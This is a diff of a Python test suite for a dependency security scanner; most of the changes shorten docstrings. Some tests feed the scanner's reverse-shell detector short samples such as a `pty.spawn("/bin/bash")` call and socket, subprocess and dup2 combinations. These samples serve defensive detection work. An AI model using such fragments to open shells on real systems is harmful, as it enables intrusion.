@@ -2266,35 +2074,7 @@ PYPROJECT_BOUNDED_RANGE_ALLOWED = {"torch"}
 
 
 def test_digest_pinned_packages_are_pinned_on_every_supported_python():
-    """A digest-pinned third-party package must be `==` pinned on every Python we support.
-
-    The two mechanisms are only coherent together. `file_sha256` deliberately reopens a
-    reviewed CRITICAL on ANY edit to the file, because the evidence records a network
-    call and not its destination, so nothing weaker can tell a benign refactor from an
-    added credential send. A `>=` spec then hands the choice of file bytes to whatever
-    upstream published most recently, so the gate turns red on release day rather than
-    on a change anyone here made. That is not hypothetical: `openai>=2.7.2` floated onto
-    3.2.0, which touched all four pinned files, and the extras shard went red on main.
-
-    `==` has to mean one version. `openai==3.*` satisfies a naive prefix test and is a
-    floating prefix match to pip, which recreates the same failure, so the specifier is
-    parsed rather than pattern-matched and a wildcard is rejected.
-
-    And `==` is strictly narrower than `>=`, so pinning the newest release silently
-    drops every interpreter that release does not support: openai 3.x needs 3.10, this
-    project supports 3.9 back to pyproject's requires-python, and a bare
-    `openai==3.2.0` does not resolve there AT ALL, where `>=2.7.2` had been quietly
-    picking 2.48.0. A pin that fixes CI by breaking an install is not a fix, so the
-    markers on the pinned lines have to cover the whole supported range between them.
-
-    Marker-only, so it stays offline and deterministic. That bounds what the coverage
-    half can see: it catches a marker partition with a hole in it (a `>= "3.11"` beside
-    a `< "3.10"` leaves 3.10 resolving to nothing), but it cannot catch a single
-    unmarked pin whose version happens not to support 3.9, because knowing that means
-    asking PyPI for the release's requires-python. Resolving the requirements on each
-    supported interpreter is what covers that, and it is done as a resolution
-    simulation rather than from here, so this module stays network-free.
-    """
+    """Digest pins need `==` pins covering every supported Python, or an upstream release turns CI red."""
     import json
     import pathlib
 
@@ -2344,7 +2124,7 @@ def test_digest_pinned_packages_are_pinned_on_every_supported_python():
         exact = (
             len(specifiers) == 1
             and specifiers[0].operator == "=="
-            # `==3.*` is a prefix match, not a pin, and pip resolves it to whatever 3.x is newest.
+            # `==3.*` is a prefix match, not a pin, and pip resolves it to the newest 3.x.
             and not specifiers[0].version.endswith(".*")
         )
         if not exact:
@@ -2373,32 +2153,11 @@ def test_digest_pinned_packages_are_pinned_on_every_supported_python():
 
 
 def test_the_toml_helpers_run_without_stdlib_tomllib(monkeypatch):
-    """The helpers above must work on 3.9/3.10, where `tomllib` does not exist.
-
-    pyproject declares requires-python >=3.9 and testpaths ["tests/security"], so a bare
-    `pytest` from the repo root runs this module on 3.9 and 3.10. `tomllib` landed in 3.11
-    (PEP 680), so an unguarded `import tomllib` there is a collection-time
-    ModuleNotFoundError, not a verdict.
-
-    Simulated rather than skipped: the interpreter running the suite is whatever CI picked
-    (3.12 today), so the below-3.11 branch is only ever reached by making the version look
-    old AND taking `tomllib` away. Doing only the second is not the same thing -- the
-    guard reads sys.version_info, not the module table.
-
-    The backport is supplied rather than required. The job that runs this suite installs
-    pytest and PyYAML and nothing that provides `tomli` (it was `tests-security` in
-    security-audit.yml, and is the `Security regression tests` step in
-    workflow-trigger-lint.yml since that job was absorbed onto a shared runner). So a test
-    that leaned on a real `tomli` being importable would
-    `importorskip` its way to green there and never once execute the branch it exists to
-    cover. Registering the stdlib parser under the name the fallback looks for keeps this
-    load-bearing on every interpreter and in CI, while still proving the fallback is what
-    gets consulted, because `import tomllib` is made to fail for the duration.
-    """
+    """CI lacks tomli, so the stdlib parser is registered as tomli to exercise the fallback branch."""
     import builtins
     import importlib
 
-    # Read the REAL version before patching; tomllib on 3.11+, else the pinned tomli.
+    # Read the real version before patching it.
     parser = (
         importlib.import_module("tomllib")
         if sys.version_info >= (3, 11)
@@ -2433,24 +2192,18 @@ def _reverse_shell_findings(source: str):
 @pytest.mark.parametrize(
     "source",
     [
-        # triton 3.8.0's _internal_testing.py, the shape that reddened main.
+        # triton 3.8.0's _internal_testing.py shape.
         "import os, tempfile\n"
         "def capture():\n"
         "    tmp = tempfile.TemporaryFile()\n"
         "    saved = os.dup(2)\n"
         "    os.dup2(tmp.fileno(), 2)\n"
         "    os.dup2(saved, 2)\n",
-        # torch's elastic redirect plumbing: dup2 and nothing else at all.
+        # torch's elastic redirect plumbing.
         "import os\ndef redirect(to_fd, from_fd):\n    os.dup2(to_fd, from_fd)\n",
     ],
 )
 def test_dup2_without_a_socket_is_not_a_reverse_shell(source):
-    """Pointing a descriptor at a FILE is ordinary, and used to be CRITICAL.
-
-    Ten of the nineteen reverse-shell entries in the committed baseline are this
-    shape and not one is a true positive, so the finding cost review time and
-    reopened whenever an unrelated release touched the file.
-    """
     assert _reverse_shell_findings(source) == []
 
 
@@ -2469,7 +2222,6 @@ def test_dup2_onto_a_socket_is_still_a_reverse_shell():
 
 
 def test_socketless_payloads_still_fire():
-    """The alternatives that never depended on dup2 are untouched."""
     assert _reverse_shell_findings('import pty\npty.spawn("/bin/bash")\n')
     assert _reverse_shell_findings(
         "import socket, subprocess\n"
@@ -2480,11 +2232,6 @@ def test_socketless_payloads_still_fire():
 
 
 def test_committed_baseline_covers_the_zoo_url_guard():
-    """unsloth-zoo's SSRF guard reads one env var and holds a blocklist of
-    metadata hostnames, next to the requests session it exists to police, so it
-    trips two combination checks. Reviewed as benign and allowlisted; without
-    these entries every Security audit run on main is red.
-    """
     path = REPO_ROOT / "scripts" / "scan_packages_baseline.json"
     entries = json.loads(path.read_text(encoding = "utf-8"))["entries"]
     checks = {
@@ -2498,14 +2245,7 @@ def test_committed_baseline_covers_the_zoo_url_guard():
 
 
 def test_a_named_reverse_shell_keeps_its_original_evidence():
-    """A file that fires on a named alternative must not have its evidence grown.
-
-    The evidence is what evidence_hash is taken over, so widening it reopens
-    every reviewed baseline entry for that file. multiprocess/tests/__init__.py
-    holds a socket, a connect, a subprocess AND a dup2, and appending the dup2
-    pairing to its evidence turned two allowlisted findings back into CRITICALs
-    and reddened the hf-stack and studio shards.
-    """
+    """Growing evidence for named matches changes evidence_hash and reopens reviewed baseline entries."""
     source = (
         "import os, socket, subprocess\n"
         "def helper():\n"
@@ -2525,14 +2265,7 @@ def test_a_named_reverse_shell_keeps_its_original_evidence():
 
 
 def test_the_evidence_pattern_is_never_narrowed():
-    """RE_REVERSE_SHELL must keep every branch, dup2 included.
-
-    It is re.DOTALL, so a match runs from the first signal to the last and a long
-    span renders as a digest of the whole thing. Dropping a branch moves the span,
-    moves the digest, and silently reopens every reviewed baseline entry taken
-    against it: doing exactly that un-suppressed 11 entries across the studio and
-    hf-stack shards. Whether dup2 alone is enough is decided in check_py_file.
-    """
+    """Dropping any branch moves the DOTALL span digest and reopens reviewed entries; check_py_file gates dup2."""
     assert sp.RE_REVERSE_SHELL.search("os.dup2(fd, 1)"), (
         "the evidence pattern must still match dup2, or every baselined "
         "reverse-shell entry containing one is re-rendered"
@@ -2545,7 +2278,6 @@ def test_the_evidence_pattern_is_never_narrowed():
 
 
 def test_a_socketed_file_renders_what_it_always_rendered():
-    """The gate must not touch evidence for anything that still fires."""
     source = (
         "import os, socket, subprocess\n"
         "def go():\n"
@@ -2561,17 +2293,7 @@ def test_a_socketed_file_renders_what_it_always_rendered():
 
 
 def test_the_fixtures_are_published_atomically() -> None:
-    """The generated archives live at fixed paths that four CI workers rewrite concurrently.
-
-    `.github/workflows/workflow-trigger-lint.yml` runs `pytest -q -n 4` over `tests/security` with
-    the default `--dist load`, which scatters tests from ONE file across all four workers. Each runs
-    the session-scoped autouse fixture and rewrites these paths while the others read them. A plain
-    `write_bytes` truncates first, so a reader can catch a half-written archive -- and it does not
-    fail with a corrupt-file error, it fails asserting scanner semantics on a short member list,
-    which is close to untraceable.
-
-    Two properties, and the second is what makes the first sound.
-    """
+    """Four xdist workers rewrite these fixed paths while others read, so publishing must be atomic."""
     import os as _os
     from pathlib import Path as _Path
 
@@ -2606,14 +2328,7 @@ def test_the_fixtures_are_published_atomically() -> None:
 
 
 def test_building_the_fixtures_leaves_the_callers_environment_alone() -> None:
-    """`build_all()` runs inside a session fixture now, so anything it leaks outlives it.
-
-    It used to assign `SOURCE_DATE_EPOCH` with no teardown. That was harmless while this file was
-    run as a script, and is not harmless when a session fixture calls it partway through a broader
-    pytest run: the value persists for the rest of the worker and every later test and subprocess
-    inherits it. Nothing in the builder reads it either -- each writer is handed the fixed timestamp
-    directly -- so the assignment was doing no work in exchange for that reach.
-    """
+    """build_all() runs in a session fixture, so leaked env vars would outlive it."""
     import os
     import sys
 
@@ -2637,7 +2352,6 @@ def test_building_the_fixtures_leaves_the_callers_environment_alone() -> None:
 
 
 def _reviewed_site_report(tmp_path, entries, findings):
-    """Run the reopened-site reporter over a hand-written baseline and return what it printed."""
     path = tmp_path / "baseline.json"
     path.write_text(json.dumps({"entries": entries}), encoding = "utf-8")
     loaded = sp._load_baseline(str(path))
@@ -2671,11 +2385,7 @@ def _exec_finding(evidence, digest = ""):
 
 
 def test_an_occurrence_added_to_a_reviewed_file_is_not_called_a_mere_change(tmp_path):
-    """A file's matches are aggregated into one finding, so appending a new `exec` reopens the
-    same `(package, file, check)` an edited one does. Membership of that triple therefore cannot
-    mean "the flagged code changed": reporting it that way sends a genuinely new occurrence down
-    the narrow "did known metaprogramming move" path, which is the one review it must not get.
-    """
+    """Matches aggregate per file, so an appended exec reopens the same key as an edited one."""
     report = _reviewed_site_report(
         tmp_path,
         [_exec_entry("L10: exec(compile(src, path, 'exec'))")],
@@ -2686,10 +2396,6 @@ def test_an_occurrence_added_to_a_reviewed_file_is_not_called_a_mere_change(tmp_
 
 
 def test_a_pin_miss_says_the_matched_code_is_unchanged(tmp_path):
-    """Identical evidence under a digest pin that no longer matches: the flagged lines did not
-    change, some other edit to the file did. Calling that "different evidence" describes the one
-    thing that is provably the same.
-    """
     evidence = "L10: exec(compile(src, path, 'exec'))"
     report = _reviewed_site_report(
         tmp_path,
@@ -2711,12 +2417,7 @@ def test_a_rewritten_match_is_called_a_rewrite_and_not_a_new_occurrence(tmp_path
 
 
 def test_a_rewritten_match_still_asks_for_the_full_read(tmp_path):
-    """Deliberate, and the reason it is pinned: a multiset diff cannot separate "this line was
-    rewritten" from "one left, an unrelated one arrived", and both leave flagged code nobody has
-    read in its current form. Reserving the full read for strict additions would send
-    `exec(compile(src, path, "exec"))` -> `exec(payload)` -- an edit, by the diff -- down the
-    narrow "did known metaprogramming move" path, which is the review that misses it.
-    """
+    """A diff cannot tell a rewrite from a swap, so rewritten matches need the full read."""
     report = _reviewed_site_report(
         tmp_path,
         [_exec_entry("L10: exec(compile(src, path, 'exec'))")],
@@ -2726,7 +2427,6 @@ def test_a_rewritten_match_still_asks_for_the_full_read(tmp_path):
 
 
 def test_a_match_that_only_disappeared_does_not_ask_for_the_full_read(tmp_path):
-    """The other side of that choice: nothing flagged arrived, so there is nothing unread."""
     report = _reviewed_site_report(
         tmp_path,
         [_exec_entry("L10: exec(one)\nL20: exec(two)")],
